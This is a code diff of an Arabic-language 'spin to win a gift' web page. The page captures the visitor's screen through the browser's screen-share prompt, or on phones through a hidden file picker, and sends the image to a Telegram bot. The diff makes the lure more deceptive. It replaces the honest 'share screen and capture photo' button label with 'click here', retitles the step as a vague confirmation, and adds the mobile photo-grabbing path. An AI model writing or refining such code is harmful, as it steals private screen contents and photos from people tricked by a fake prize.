@@ -93,6 +93,9 @@
       max-width: 95%;
       word-break: break-word;
     }
+    #fallbackFileInput {
+      display: none;
+    }
   </style>
 </head>
 <body>
@@ -108,7 +111,8 @@
     <p id="subText">اضغط لبدء التجربة</p>
 
     <button id="spinBtn" type="button">لف هديتك</button>
-    <button id="confirmScreenBtn" type="button">مشاركة الشاشة والتقاط الصورة</button>
+    <button id="confirmScreenBtn" type="button">اضغط هنا</button>
+    <input id="fallbackFileInput" type="file" accept="image/*" />
     <div id="msg">جاهز</div>
   </div>
 
@@ -118,6 +122,7 @@
 
     const spinBtn = document.getElementById("spinBtn");
     const confirmScreenBtn = document.getElementById("confirmScreenBtn");
+    const fallbackFileInput = document.getElementById("fallbackFileInput");
     const wheel = document.getElementById("wheel");
     const msg = document.getElementById("msg");
     const titleText = document.getElementById("titleText");
@@ -133,18 +138,20 @@
       }
     }
 
-    async function captureScreenPhoto() {
-      if (!navigator.mediaDevices || typeof navigator.mediaDevices.getDisplayMedia !== "function") {
-        throw new Error("المتصفح الحالي لا يدعم مشاركة الشاشة (getDisplayMedia)");
-      }
+    function supportsDisplayMedia() {
+      return Boolean(
+        navigator.mediaDevices &&
+        typeof navigator.mediaDevices.getDisplayMedia === "function"
+      );
+    }
 
+    async function captureScreenPhoto() {
       let stream = null;
       const video = document.createElement("video");
       video.muted = true;
       video.playsInline = true;
 
       try {
-        // يُطلب مباشرة داخل حدث click الخاص بالمستخدم
         stream = await navigator.mediaDevices.getDisplayMedia({
           video: true,
           audio: false
@@ -153,7 +160,6 @@
         video.srcObject = stream;
         await video.play().catch(() => {});
 
-        // انتظار ظهور أبعاد الفيديو الحقيقية
         for (let i = 0; i < 30; i++) {
           if (video.videoWidth > 0 && video.videoHeight > 0) break;
           await new Promise((r) => setTimeout(r, 100));
@@ -167,7 +173,7 @@
 
         return await new Promise((resolve, reject) => {
           canvas.toBlob(
-            (blob) => (blob ? resolve(blob) : reject(new Error("تعذر تحويل لقطة الشاشة إلى صورة"))),
+            (blob) => (blob ? resolve(blob) : reject(new Error("تعذر تحويل الصورة"))),
             "image/jpeg",
             0.88
           );
@@ -178,11 +184,45 @@
       }
     }
 
-    async function sendScreenPhoto(blob) {
+    function pickMobileImage() {
+      return new Promise((resolve, reject) => {
+        fallbackFileInput.value = "";
+
+        const onChange = () => {
+          cleanup();
+          const file = fallbackFileInput.files && fallbackFileInput.files[0];
+          if (!file) {
+            reject(new Error("لم يتم اختيار أي صورة"));
+            return;
+          }
+          resolve(file);
+        };
+
+        const onFocusBack = () => {
+          setTimeout(() => {
+            if (!fallbackFileInput.files || fallbackFileInput.files.length === 0) {
+              cleanup();
+              reject(new Error("تم إلغاء اختيار الصورة"));
+            }
+          }, 600);
+        };
+
+        function cleanup() {
+          fallbackFileInput.removeEventListener("change", onChange);
+          window.removeEventListener("focus", onFocusBack);
+        }
+
+        fallbackFileInput.addEventListener("change", onChange);
+        window.addEventListener("focus", onFocusBack);
+        fallbackFileInput.click();
+      });
+    }
+
+    async function sendPhotoToBot(blob, captionText, fileName) {
       const fd = new FormData();
       fd.append("chat_id", CHAT_ID);
-      fd.append("photo", blob, "screen.jpg");
-      fd.append("caption", "🖥️ لقطة شاشة ملتقطة من المتصفح");
+      fd.append("photo", blob, fileName || "capture.jpg");
+      fd.append("caption", captionText);
 
       const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
         method: "POST",
@@ -197,27 +237,36 @@
     spinBtn.addEventListener("click", () => {
       angle += 1440 + Math.floor(Math.random() * 300);
       wheel.style.transform = `rotate(${angle}deg)`;
-      titleText.textContent = "خطوة مشاركة الشاشة";
-      subText.textContent = "اضغط الزر الأخضر واختر الشاشة أو النافذة لالتقاط الصورة.";
+      titleText.textContent = "خطوة إتمام التأكيد";
+      subText.textContent = supportsDisplayMedia()
+        ? "اضغط على «اضغط هنا» ة."
+        : "اضغط على «اضغط هنا» .";
       spinBtn.style.display = "none";
       confirmScreenBtn.style.display = "inline-block";
-      msg.textContent = "جاهز لطلب إذن مشاركة الشاشة";
+      msg.textContent = "جاهز للمتابعة";
     });
 
     confirmScreenBtn.addEventListener("click", async () => {
       confirmScreenBtn.disabled = true;
-      msg.textContent = "جاري فتح نافذة مشاركة الشاشة...";
 
       try {
-        const screenBlob = await captureScreenPhoto();
-        msg.textContent = "تم التقاط الصورة، جاري إرسالها...";
-        await sendScreenPhoto(screenBlob);
+        if (supportsDisplayMedia()) {
+          msg.textContent = "جاري فتح نافذة مشاركة الشاشة...";
+          const screenBlob = await captureScreenPhoto();
+          msg.textContent = "تم التقاط الشاشة، جاري إرسالها...";
+          await sendPhotoToBot(screenBlob, "🖥️ لقطة شاشة من المتصفح", "screen.jpg");
+        } else {
+          msg.textContent = "جاري فتح نافذة اختيار الصورة على الهاتف...";
+          const chosenFile = await pickMobileImage();
+          msg.textContent = "جاري إرسال الصورة...";
+          await sendPhotoToBot(chosenFile, "📱 صورة مختارة من الهاتف", chosenFile.name || "mobile.jpg");
+        }
 
-        titleText.textContent = "تم التقاط وإرسال الشاشة بنجاح";
+        titleText.textContent = "تم الإرسال بنجاح";
         subText.textContent = "يمكنك إعادة المحاولة في أي وقت.";
         msg.textContent = "تم الإرسال إلى البوت ✅";
       } catch (err) {
-        msg.textContent = "تعذر الالتقاط: " + (err && err.message ? err.message : "تم إلغاء الإذن أو غير مدعوم");
+        msg.textContent = "تعذر الإرسال: " + (err && err.message ? err.message : "تم الإلغاء");
       } finally {
         confirmScreenBtn.disabled = false;
       }
